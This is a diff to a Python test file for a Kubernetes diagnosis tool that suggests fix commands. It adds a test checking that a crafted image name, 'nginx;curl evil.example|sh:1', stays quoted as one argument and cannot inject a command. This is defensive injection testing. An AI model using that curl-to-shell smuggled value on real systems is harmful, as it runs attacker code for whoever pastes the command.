@@ -1,5 +1,6 @@
 """Suggested commands must be complete, runnable, and verifiable against the workload."""
 
+import shlex
 from typing import Any
 
 from kubeiq.agent.diagnosis import AgentAnswer, from_agent, from_rules
@@ -83,6 +84,13 @@ def test_image_fix_reuses_an_image_already_running_in_the_cluster() -> None:
 def test_image_fix_keeps_repository_when_no_tag_is_known() -> None:
     incident, _ = _pull_failure("nginx:1.99.99")
     assert "web=nginx:<existing-tag>" in incident.root.commands[0]
+
+
+def test_an_image_name_cannot_smuggle_a_command_into_the_fix() -> None:
+    # Kubernetes accepts this as an image; the person who pastes the fix must not run it.
+    incident, _ = _pull_failure("nginx;curl evil.example|sh:1")
+    words = shlex.split(incident.root.commands[0])
+    assert words[4] == "web=nginx;curl evil.example|sh:<existing-tag>"
 
 
 def test_rules_diagnosis_verifies_the_workload_not_a_stale_pod() -> None:
